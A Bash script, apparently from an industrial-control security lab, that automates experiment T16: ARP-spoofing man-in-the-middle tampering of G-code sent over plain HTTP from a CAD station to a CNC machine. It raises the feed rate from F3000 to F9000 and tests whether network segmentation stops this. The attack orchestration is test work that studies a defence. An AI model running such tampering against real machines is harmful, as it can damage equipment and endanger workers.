@@ -1,0 +1,161 @@
+#!/usr/bin/env bash
+# Eksperyment T16: kontrolowana podmiana G-code w locie (Tampering, ATT&CK T0830 + T0843).
+# Trzy pozycje atakującego, wszystkie na kanale C01 (stacja CAD -> obrabiarka, jawny HTTP 8080):
+#   A. v0, z przejętego komputera biurowego (biuro-pc) w płaskiej sieci — podmiana UDANA,
+#   B. v1, z przejętego biura (Z6) — ten sam atak NIEUDANY (segmentacja odcina biuro od OT),
+#   C. v1, z przejętego urządzenia wewnątrz strefy Z1 (atakujacy-z1) — podmiana UDANA (ryzyko ZG10:
+#      C01 nadal bez kontroli integralności, segmentacja nie chroni przed atakującym w strefie OT).
+# Narzędzie: lab/obrazy/atakujacy/podmien_gcode.py (arpspoof + nftables redirect + proxy HTTP).
+# Dowód podmiany: obrabiarka loguje `program_wczytany` z innym SHA-256 niż stacja CAD w `program_wyslany`.
+# Wynik w evidence/etap-4/ (nagrania, zrzuty tshark, konsola atakującego, logi labu, liczniki zapór).
+#
+# Uruchomienie: make t16. Oba laby muszą być wyłączone (make v0-down v1-down); skrypt je zatrzymuje.
+set -euo pipefail
+cd "$(dirname "$0")/.."
+
+OUT=evidence/etap-4
+PODMIEN=/usr/local/bin/podmien_gcode.py
+TSHARK=(docker run --rm --network none -v "$PWD/$OUT:/cap:ro" --entrypoint tshark wood-tech/atakujacy:dev -n)
+KONSOLA=$OUT/konsola-t16.txt
+LEGALNY=$(sha256sum lab/v0/serwer/projekty/blat-stolu.nc | cut -d' ' -f1)
+
+mkdir -p "$OUT"
+rm -f "$OUT"/*.pcap "$OUT"/zrzut-t16-*.txt "$KONSOLA" "$OUT"/logi-*.txt "$OUT/zapory-v1.txt"
+echo "# Eksperyment T16: podmiana G-code w locie. Legalny SHA-256 blat-stolu.nc: $LEGALNY" >"$KONSOLA"
+
+# Wynik etapu: na ekran i do konsoli atakującego (podsumowanie na końcu czyta ją po słowie WYNIK).
+wynik() {
+  echo "$1"
+  echo "$1" >>"$KONSOLA"
+}
+
+# Nagrywarka na mostach hosta (bez sudo, tcpdump z obrazu routera).
+nagraj() {
+  docker run -d --rm --name "wt-t16-$2" --net host --cap-add NET_RAW --cap-add NET_ADMIN \
+    -v "$PWD/$OUT:/cap" --entrypoint timeout wood-tech/router:dev "$CZAS" \
+    tcpdump -i "$1" -nn -U -w "/cap/$2.pcap" >/dev/null
+}
+
+# Wczytane przez obrabiarkę skróty programu blat-stolu.nc (po jednym rekordzie JSON na linię).
+skroty_cnc1() {
+  docker compose -f "$COMPOSE" --profile atak logs --no-log-prefix cnc-1 2>/dev/null |
+    grep program_wczytany | grep blat-stolu.nc | grep -o '"sha256": "[0-9a-f]*"' | cut -d'"' -f4
+}
+
+# Czeka (do 100 s) aż cnc-1 odbierze legalny program — punkt odniesienia przed atakiem.
+czekaj_na_legalny() {
+  for _ in $(seq 1 50); do
+    if skroty_cnc1 | grep -q "$LEGALNY"; then return 0; fi
+    sleep 2
+  done
+  echo "UWAGA: cnc-1 nie odebrała legalnego programu (routing?)" >>"$KONSOLA"
+}
+
+# Czeka (do 90 s) aż cnc-1 wykona program o SHA innym niż legalny (dowód podmiany). Zwraca 0/1.
+czekaj_na_podmiane() {
+  for _ in $(seq 1 45); do
+    if skroty_cnc1 | grep -qv "$LEGALNY" && [ "$(skroty_cnc1 | grep -cv "$LEGALNY")" -gt 0 ]; then return 0; fi
+    sleep 2
+  done
+  return 1
+}
+
+# ---------------------------------------------------------------------------------------------------
+# Pozycja A: v0, podmiana z przejętego biura w płaskiej sieci.
+# ---------------------------------------------------------------------------------------------------
+COMPOSE=lab/v0/compose.yaml
+CZAS=130
+docker compose -f "$COMPOSE" --profile atak up -d --build
+echo "[A] v0: czekam na pierwszy legalny program"
+czekaj_na_legalny
+nagraj wt0-zaklad v0-zaklad
+sleep 2
+echo "[A] v0: podmiana w locie z biura (cad 10.10.0.41 <-> cnc-1 10.10.0.11, F3000 -> F9000)"
+docker compose -f "$COMPOSE" --profile atak exec -T -d biuro-pc \
+  python3 "$PODMIEN" --ofiara-a 10.10.0.41 --ofiara-b 10.10.0.11 --szukaj F3000 --wstaw F9000 --czas 90
+if czekaj_na_podmiane; then wynik "[A] WYNIK: podmiana z biura UDANA (v0)"; else wynik "[A] WYNIK: brak podmiany (v0)"; fi
+docker wait wt-t16-v0-zaklad >/dev/null 2>&1 || true
+docker compose -f "$COMPOSE" --profile atak logs --no-color --timestamps cad-stacja cnc-1 2>/dev/null |
+  grep -E 'program_wyslany|program_wczytany|przeciazenie_wrzeciona' | sort -t '|' -k2,2 >"$OUT/logi-v0.txt"
+{
+  echo "# Pozycja A (v0): stacja CAD wysłała legalny SHA, obrabiarka wykonała inny (podmiana w locie)."
+  echo "# Legalny SHA-256 blat-stolu.nc: $LEGALNY"
+  echo "# Wykonane przez cnc-1 (program_wczytany):"
+  skroty_cnc1 | sort -u | sed 's/^/#   /'
+  echo
+  strumien=$("${TSHARK[@]}" -r /cap/v0-zaklad.pcap -Y 'http.request.method == "POST" && ip.dst == 10.10.0.11' \
+    -T fields -e tcp.stream 2>/dev/null | sed -n 1p)
+  if [ -n "$strumien" ]; then
+    "${TSHARK[@]}" -r /cap/v0-zaklad.pcap -q -z "follow,tcp,ascii,$strumien" 2>/dev/null
+  else
+    echo "brak żądania POST /program w nagraniu"
+  fi
+} >"$OUT/zrzut-t16-1-podmiana-v0.txt"
+docker compose -f "$COMPOSE" --profile atak down
+
+# ---------------------------------------------------------------------------------------------------
+# Pozycje B i C: v1, ten sam atak z biura (nieudany) i z wnętrza strefy Z1 (udany).
+# ---------------------------------------------------------------------------------------------------
+COMPOSE=lab/v1/compose.yaml
+CZAS=170
+make v1-certs v1-passwd
+docker compose -f "$COMPOSE" --profile atak up -d --build
+echo "[B/C] v1: czekam na pierwszy legalny program przez zaporę OT"
+czekaj_na_legalny
+nagraj wt1-z1 v1-z1-komorka
+nagraj wt1-z6 v1-z6-biuro
+sleep 2
+
+echo "[B] v1: ten sam atak z biura (Z6), oczekiwane niepowodzenie"
+docker compose -f "$COMPOSE" --profile atak exec -T -d biuro-pc \
+  python3 "$PODMIEN" --ofiara-a 10.10.30.41 --ofiara-b 10.10.11.11 --szukaj F3000 --wstaw F9000 --czas 45
+sleep 48
+if skroty_cnc1 | grep -qv "$LEGALNY" && [ "$(skroty_cnc1 | grep -cv "$LEGALNY")" -gt 0 ]; then
+  wynik "[B] WYNIK: z biura podmiana UDANA (nieoczekiwane!)"
+else
+  wynik "[B] WYNIK: z biura podmiana NIEUDANA (segmentacja) - zgodnie z oczekiwaniem"
+fi
+
+echo "[C] v1: podmiana z wnętrza strefy Z1 (fw-ot 10.10.11.254 <-> cnc-1 10.10.11.11)"
+docker compose -f "$COMPOSE" --profile atak exec -T -d atakujacy-z1 \
+  python3 "$PODMIEN" --ofiara-a 10.10.11.254 --ofiara-b 10.10.11.11 --szukaj F3000 --wstaw F9000 --czas 90
+if czekaj_na_podmiane; then wynik "[C] WYNIK: z wnetrza Z1 podmiana UDANA (ryzyko ZG10)"; else wynik "[C] WYNIK: brak podmiany (Z1)"; fi
+
+docker wait wt-t16-v1-z1-komorka wt-t16-v1-z6-biuro >/dev/null 2>&1 || true
+docker compose -f "$COMPOSE" --profile atak logs --no-color --timestamps cad-stacja cnc-1 2>/dev/null |
+  grep -E 'program_wyslany|program_wczytany|przeciazenie_wrzeciona' | sort -t '|' -k2,2 >"$OUT/logi-v1.txt"
+{
+  for zapora in fw-it fw-ot; do
+    echo "# $zapora: nft list chain inet filter forward"
+    docker compose -f "$COMPOSE" --profile atak exec -T "$zapora" nft list chain inet filter forward
+    echo
+  done
+} >"$OUT/zapory-v1.txt"
+
+{
+  echo "# Pozycja B (v1, biuro Z6): ten sam atak co w v0 nie przechwytuje kanału C01 — z biura nie ma drogi do OT."
+  echo "# Ramki z biura (10.10.40.66) w strefie komórki Z1: $("${TSHARK[@]}" -r /cap/v1-z6-biuro.pcap \
+    -Y 'ip.addr == 10.10.11.11' -T fields -e frame.number 2>/dev/null | wc -l)"
+  echo "# SYN z biura do obrabiarki na :8080 bez odpowiedzi (same próby): "
+  "${TSHARK[@]}" -r /cap/v1-z6-biuro.pcap -Y 'tcp.dstport == 8080 && tcp.flags.syn == 1' 2>/dev/null | sed -n '1,10p'
+} >"$OUT/zrzut-t16-2-biuro-v1.txt"
+{
+  echo "# Pozycja C (v1, wnętrze Z1): atakujący w strefie komórki podmienia G-code w locie mimo segmentacji."
+  echo "# Legalny SHA-256 blat-stolu.nc: $LEGALNY"
+  echo "# Wykonane przez cnc-1 (program_wczytany):"
+  skroty_cnc1 | sort -u | sed 's/^/#   /'
+  echo
+  strumien=$("${TSHARK[@]}" -r /cap/v1-z1-komorka.pcap -Y 'http.request.method == "POST" && ip.dst == 10.10.11.11' \
+    -T fields -e tcp.stream 2>/dev/null | sed -n '$p')
+  if [ -n "$strumien" ]; then
+    "${TSHARK[@]}" -r /cap/v1-z1-komorka.pcap -q -z "follow,tcp,ascii,$strumien" 2>/dev/null
+  else
+    echo "brak żądania POST /program w nagraniu"
+  fi
+} >"$OUT/zrzut-t16-3-wnetrze-v1.txt"
+docker compose -f "$COMPOSE" --profile atak down
+
+echo
+echo "=== Podsumowanie (konsola-t16.txt) ==="
+grep WYNIK "$KONSOLA" 2>/dev/null || grep -h "WYNIK" "$OUT"/*.txt 2>/dev/null || true
+ls -l "$OUT"
